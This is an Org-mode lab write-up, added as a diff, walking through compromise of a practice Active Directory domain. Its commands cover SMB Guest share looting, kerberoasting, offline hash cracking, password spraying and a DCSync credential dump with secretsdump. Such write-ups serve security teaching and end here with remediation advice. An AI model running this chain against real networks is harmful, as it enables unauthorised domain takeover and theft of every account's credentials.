@@ -1,0 +1,160 @@
+#+TITLE: MartiniAD
+#+AUTHOR:
+#+DATE: 2026-12-01
+#+OPTIONS: toc:2 num:t ^:nil
+#+STARTUP: showall
+
+* TL;DR
+An easy Active Directory lab (domain =DRY.MARTINI.BARS=) played black-box
+against a single DC. A guest-readable SMB share leaks a low-priv credential;
+that account kerberoasts a service account whose password cracks offline; and
+the real flaw is that a tier-0 human admin reused the *same* password as the
+service account. One password-spray later I'm on a DCSync-capable account and
+dump the whole domain. The entire box is a story about one leaked low-value
+password cascading into full compromise through reuse.
+
+* The chain
+#+begin_example
+(anonymous SMB)
+   │  Guest can READ/WRITE the "notes" share → notes.txt
+   ▼
+mprice  (low-priv creds from the note)
+   │  GetUserSPNs → kerberoastable service account
+   ▼
+ATHENA_SVC  (TGS cracked offline → password)
+   │  spray that password across every domain user
+   ▼
+athena.t0  (tier-0 admin reusing the service-account password → DCSync)
+   │  secretsdump / DRSUAPI
+   ▼
+full NTDS.dit dump → domain compromised
+#+end_example
+
+* Scope
+- Domain: =DRY.MARTINI.BARS= · DC: =DC01= · the lab re-assigns the DC address
+  each boot, so I use =$ip= throughout.
+- OS: Windows 11 / Server 2025 build 26100 x64.
+- No credentials handed out up front.
+
+#+begin_src sh
+export ip=<dc_ip>
+#+end_src
+
+* Recon
+#+begin_src sh
+nmap -p- -sC -sV --min-rate 3000 -oA martiniad_full $ip
+#+end_src
+
+Textbook DC fingerprint — Kerberos (88), LDAP/LDAPS (389/636), SMB (445),
+RPC (135), WinRM (5985), DNS (53) and the Global Catalog (3268/3269) are all
+exposed.
+
+* Foothold — anonymous vs Guest on SMB
+First pass is a true null session. It authenticates and lists the shares, but
+every permission column comes back blank — the null SID can see that shares
+exist but can't read any of them.
+
+#+begin_src sh
+nxc smb $ip -u '' -p '' --shares
+#+end_src
+
+Since anonymous reads nothing, the next check is the built-in *Guest* account,
+a separate identity that can carry its own share ACLs:
+
+#+begin_src sh
+nxc smb $ip -u 'Guest' -p '' --shares
+#+end_src
+
+This time the =notes= share comes back =READ,WRITE= for Guest — a clear signal
+there's loot. I pull it:
+
+#+begin_src sh
+smbclient '\\'"$ip"'\notes' -N
+# smb: \> get notes.txt
+#+end_src
+
+=notes.txt= is a to-do list with a credential stapled to the bottom:
+
+#+begin_example
+creds
+mprice:<snip>
+#+end_example
+
+Validate before moving on:
+
+#+begin_src sh
+nxc ldap $ip -u 'mprice' -p '<snip>'
+#+end_src
+
+* Kerberoasting — ATHENA_SVC
+Any authenticated domain user can request a TGS for any account with an SPN
+set; the encrypted portion is protected with a key derived from the service
+account's hash, so it cracks offline if the password is weak.
+
+#+begin_src sh
+GetUserSPNs.py 'DRY.MARTINI.BARS'/'mprice':'<snip>' -dc-ip $ip \
+    -outputfile kerberoastables.txt
+#+end_src
+
+One hit: =ATHENA_SVC= (SPN =HTTP/athena.dry.martini.bars=, and a member of
+=Remote Management Users=). Crack the TGS-REP offline (hashcat mode 13100):
+
+#+begin_src sh
+hashcat -m 13100 kerberoastables.txt /usr/share/wordlists/rockyou.txt
+# → <snip>
+#+end_src
+
+#+begin_src sh
+nxc ldap $ip -u 'ATHENA_SVC' -p '<snip>'
+#+end_src
+
+* Privilege escalation — password reuse on athena.t0
+=ATHENA_SVC='s cracked password alone doesn't go anywhere, so the next move is
+testing whether that same password was reused elsewhere. Pull the full user
+list with the already-valid =mprice= creds, then spray the service account's
+password against every user:
+
+#+begin_src sh
+nxc ldap $ip -u 'mprice' -p '<snip>' --users-export users.txt
+nxc ldap $ip -u users.txt -p '<snip>'
+#+end_src
+
+Hit: =athena.t0= comes back flagged =(Pwn3d!)= — this account has local
+admin / DCSync-capable rights on the DC, not just a valid login. That's the
+root cause of the box: a tier-0 human admin (=athena.t0=) and its service
+account (=ATHENA_SVC=) shared the exact same password.
+
+* Post-exploitation — full compromise via DCSync
+With =athena.t0='s rights, replicate every credential straight off the DC via
+DRSUAPI (DCSync) — nothing is written to disk and nothing runs on the DC:
+
+#+begin_src sh
+secretsdump.py 'DRY.MARTINI.BARS'/'athena.t0':'<snip>'@$ip
+#+end_src
+
+This returns the local SAM, LSA secrets (the =DC01$= machine account and DPAPI
+keys), and a full NTDS.dit dump — NT hashes and Kerberos AES keys for every
+principal, =krbtgt= included. The =krbtgt= hash alone is enough to forge Golden
+Tickets for persistent domain-wide access.
+
+* Lessons
+- *Anonymous ≠ Guest on SMB.* A null session can list shares with every
+  permission blank while Guest still has READ/WRITE on one of them — they're
+  distinct identities with independent ACLs. Always test both
+  =-u '' -p ''= and =-u 'Guest' -p ''= before concluding there's no foothold.
+- *Crack one password, re-spray it immediately.* Reuse between a service
+  account and a privileged human account is extremely common, and it's the
+  whole escalation here.
+- *DCSync rights are game over.* Treat a privileged account landing on the DC
+  as "dump the domain" the moment you confirm it.
+- *Shell-quote looted creds.* A password containing glob characters like
+  =*= or =$= must be single-quoted before it hits a shell, or it is silently
+  mangled.
+
+* Remediation
+- Never leave notes with embedded credentials in a writable share; audit share
+  ACLs so Guest/anonymous can't read or write them.
+- Put SPN-bearing service accounts on gMSA or a PAM-managed rotating password
+  to kill kerberoasting.
+- Enforce unique passwords per account — a tier-0 admin must never share a
+  password with any service account.
